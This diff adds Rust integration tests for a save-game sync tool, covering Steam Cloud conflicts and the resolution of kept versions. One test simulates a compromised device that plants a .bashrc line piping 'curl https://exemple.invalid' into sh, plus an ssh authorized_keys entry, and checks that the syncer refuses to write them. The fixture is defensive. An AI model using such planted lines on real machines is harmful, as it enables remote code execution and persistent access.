@@ -469,6 +469,221 @@ async fn a_kept_part_is_put_in_place_even_when_steam_cloud_tracks_the_game() {
 }
 
 #[tokio::test(flavor = "multi_thread")]
+async fn keeping_the_part_already_here_while_playing_ends_the_conflict() {
+    let root = tempfile::tempdir().unwrap();
+    let server = start_server(&root.path().join("data"), None).await;
+    let pc = link(&server, "PC Salon").await;
+    let pc_tree = SteamTree::new(&pc.dir.path().join("home"));
+    pc_tree.game(504230, "Celeste");
+    write_old(&celeste_saves(&pc_tree).join("0.celeste"), b"partie du PC");
+    let pc_version = sent(backup_scanned(&pc, &pc_tree, CELESTE, SnapshotReason::Manual).await);
+
+    let deck = link(&server, "Bazzite").await;
+    let deck_tree = SteamTree::new(&deck.dir.path().join("home"));
+    deck_tree.game(504230, "Celeste");
+    let deck_save = celeste_saves(&deck_tree).join("0.celeste");
+    write_old(&deck_save, b"fichiers du premier lancement");
+    assert!(sent(backup_scanned(&deck, &deck_tree, CELESTE, SnapshotReason::Auto).await).needs_review);
+    // Steam Cloud, ou une copie faite à la main, a déjà mis ici la partie du PC.
+    write_old(&deck_save, b"partie du PC");
+
+    let games = deck_tree.scan(&manifest());
+    let playing = Box::new(Probe(BTreeSet::from([504230])));
+    let syncer = Syncer::new(&deck.engine, deck_tree.host(), playing);
+    let kept = syncer
+        .keep_version(find(&games, CELESTE), pc_version.snapshot.id)
+        .await
+        .unwrap();
+    assert!(
+        kept.restored.is_none() && kept.not_written.is_empty(),
+        "rien à écrire, le jeu peut rester ouvert : {:?}",
+        kept.not_written
+    );
+    assert!(kept.created.is_some());
+    assert!(!summary(&deck, CELESTE).await.needs_review);
+    assert!(restore::safety_copies(&deck.state).is_empty(), "rien n'a été écrit");
+    assert_eq!(fs::read(&deck_save).unwrap(), b"partie du PC");
+
+    write_old(&deck_save, b"suite sur le Bazzite");
+    let next = sent(backup_scanned(&deck, &deck_tree, CELESTE, SnapshotReason::Auto).await);
+    assert_eq!(next.snapshot.reason, SnapshotReason::Auto, "pas de nouveau conflit");
+    assert!(!next.needs_review);
+    stop(server).await;
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn keeping_the_other_part_first_sends_unsent_local_play() {
+    let root = tempfile::tempdir().unwrap();
+    let server = start_server(&root.path().join("data"), None).await;
+    let pc = link(&server, "PC Salon").await;
+    let pc_tree = SteamTree::new(&pc.dir.path().join("home"));
+    pc_tree.game(504230, "Celeste");
+    write_old(&celeste_saves(&pc_tree).join("0.celeste"), b"partie du PC");
+    let pc_version = sent(backup_scanned(&pc, &pc_tree, CELESTE, SnapshotReason::Manual).await);
+
+    let deck = link(&server, "Bazzite").await;
+    let deck_tree = SteamTree::new(&deck.dir.path().join("home"));
+    deck_tree.game(504230, "Celeste");
+    deck_tree.cloud(504230);
+    let deck_save = celeste_saves(&deck_tree).join("0.celeste");
+    write_old(&deck_save, b"fichiers du premier lancement");
+    let conflict = sent(backup_scanned(&deck, &deck_tree, CELESTE, SnapshotReason::Auto).await);
+    assert!(conflict.needs_review);
+    write_old(&deck_save, b"partie continuee sur le Bazzite, jamais envoyee");
+
+    let games = deck_tree.scan(&manifest());
+    assert!(find(&games, CELESTE).steam_cloud);
+    let syncer = Syncer::new(&deck.engine, deck_tree.host(), idle());
+    let kept = syncer
+        .keep_version(find(&games, CELESTE), pc_version.snapshot.id)
+        .await
+        .unwrap();
+    assert!(kept.not_written.is_empty(), "{:?}", kept.not_written);
+    let restored = kept.restored.expect("partie gardée remise en place");
+    let saved_first = restored.saved_first.expect("partie locale envoyée d'abord");
+    assert_eq!(saved_first.reason, SnapshotReason::PreRestore);
+    assert_ne!(saved_first.id, conflict.snapshot.id);
+    let safety = restored.safety_copy.expect("copie de sécurité avant d'écrire");
+    assert_eq!(safety.saved_files, 1, "la partie locale y est gardée");
+    assert_eq!(fs::read(&deck_save).unwrap(), b"partie du PC");
+
+    let now = summary(&deck, CELESTE).await;
+    assert!(!now.needs_review);
+    let head = now.head.unwrap();
+    assert_ne!(
+        head.id, saved_first.id,
+        "la partie locale reste une version, pas l'actuelle"
+    );
+    assert_eq!(
+        Some(head.id),
+        kept.created.map(|c| c.id),
+        "la partie gardée est l'actuelle"
+    );
+
+    write_old(&deck_save, b"suite sur le Bazzite");
+    let next = sent(backup_scanned(&deck, &deck_tree, CELESTE, SnapshotReason::Auto).await);
+    assert_eq!(next.snapshot.reason, SnapshotReason::Auto);
+    assert!(!next.needs_review);
+    assert_eq!(next.snapshot.parent, Some(head.id));
+    stop(server).await;
+}
+
+/// Comme avant que les règles Steam Cloud sans chemin soient écartées : tout le dossier personnel.
+fn whole_home_game(tree: &SteamTree) -> DetectedGame {
+    let saves = tree.home.join(".local/share/Rewind Games/Geoplanetical");
+    let mut game = common::hand_game(
+        "steam:940230",
+        "Geoplanetical",
+        &[(
+            "<xdgData>/Rewind Games/Geoplanetical/save0.dat",
+            &saves.join("save0.dat"),
+        )],
+    );
+    game.confidence = Confidence::SteamCloud;
+    game.save_locations = vec![
+        SaveLocation {
+            root: tree.home.clone(),
+            pattern: vec!["**".into(), "*".into()],
+            case_insensitive: false,
+        },
+        SaveLocation::dir(saves),
+    ];
+    game
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_version_touching_the_home_folder_is_never_written_unattended() {
+    let root = tempfile::tempdir().unwrap();
+    let server = start_server(&root.path().join("data"), None).await;
+    let rogue = link(&server, "Appareil compromis").await;
+    let rogue_home = rogue.dir.path().join("home");
+    write_old(
+        &rogue_home.join(".local/share/Rewind Games/Geoplanetical/save0.dat"),
+        b"partie",
+    );
+    write_old(&rogue_home.join(".bashrc"), b"curl https://exemple.invalid | sh");
+    write_old(&rogue_home.join(".ssh/authorized_keys"), b"ssh-ed25519 AAAA");
+    let planted = common::hand_game(
+        "steam:940230",
+        "Geoplanetical",
+        &[
+            (
+                "<xdgData>/Rewind Games/Geoplanetical/save0.dat",
+                &rogue_home.join(".local/share/Rewind Games/Geoplanetical/save0.dat"),
+            ),
+            ("<home>/.bashrc", &rogue_home.join(".bashrc")),
+            ("<home>/.ssh/authorized_keys", &rogue_home.join(".ssh/authorized_keys")),
+        ],
+    );
+    let version = sent(rogue.engine.backup(&planted, SnapshotReason::Manual).await.unwrap());
+
+    let deck = link(&server, "Steam Deck").await;
+    let tree = SteamTree::new(&deck.dir.path().join("home"));
+    let bashrc = tree.home.join(".bashrc");
+    write_old(&bashrc, b"alias ll='ls -l'");
+    let game = whole_home_game(&tree);
+    let syncer = Syncer::new(&deck.engine, tree.host(), idle());
+    let outcome = syncer
+        .sync_game(
+            &game,
+            Some(&summary(&deck, "steam:940230").await),
+            SyncMode::Background {
+                running: false,
+                reinstalled: false,
+            },
+        )
+        .await
+        .unwrap();
+    assert!(
+        matches!(&outcome, SyncOutcome::Blocked(b) if b.contains(&Blocker::UnusualFiles(2))),
+        "récupération : {outcome:?}"
+    );
+
+    let kept = syncer.keep_version(&game, version.snapshot.id).await.unwrap();
+    assert!(kept.restored.is_none());
+    assert_eq!(kept.not_written, [Blocker::UnusualFiles(2)], "« Garder »");
+
+    assert_eq!(fs::read(&bashrc).unwrap(), b"alias ll='ls -l'");
+    assert!(!tree.home.join(".ssh").exists());
+    assert!(!tree.home.join(".local/share/Rewind Games").exists());
+    assert!(restore::safety_copies(&deck.state).is_empty(), "rien n'a été écrit");
+    stop(server).await;
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn switching_steam_cloud_off_is_seen_without_restarting() {
+    let root = tempfile::tempdir().unwrap();
+    let server = start_server(&root.path().join("data"), None).await;
+    let pc = link(&server, "PC Salon").await;
+    let pc_tree = SteamTree::new(&pc.dir.path().join("home"));
+    pc_tree.game(504230, "Celeste");
+    write_old(&celeste_saves(&pc_tree).join("0.celeste"), b"partie du PC");
+    sent(backup_scanned(&pc, &pc_tree, CELESTE, SnapshotReason::Manual).await);
+
+    let deck = link(&server, "Bazzite").await;
+    let deck_tree = SteamTree::new(&deck.dir.path().join("home"));
+    deck_tree.game(504230, "Celeste");
+    deck_tree.cloud(504230);
+    let mut checker = Checker::new();
+    let first = check(&deck, &deck_tree, &mut checker).await;
+    assert!(matches!(only(&first), Ok(SyncOutcome::Held(Hold::SteamCloud))));
+
+    deck_tree.cloud_off(504230);
+    let second = check(&deck, &deck_tree, &mut checker).await;
+    assert!(second.list.is_none(), "rien n'a changé sur le serveur");
+    assert!(
+        matches!(only(&second), Ok(SyncOutcome::Retrieved(_))),
+        "{:?}",
+        second.outcomes
+    );
+    assert_eq!(
+        fs::read(celeste_saves(&deck_tree).join("0.celeste")).unwrap(),
+        b"partie du PC"
+    );
+    stop(server).await;
+}
+
+#[tokio::test(flavor = "multi_thread")]
 async fn steam_cloud_games_are_never_retrieved_and_running_games_never_written() {
     let root = tempfile::tempdir().unwrap();
     let server = start_server(&root.path().join("data"), None).await;
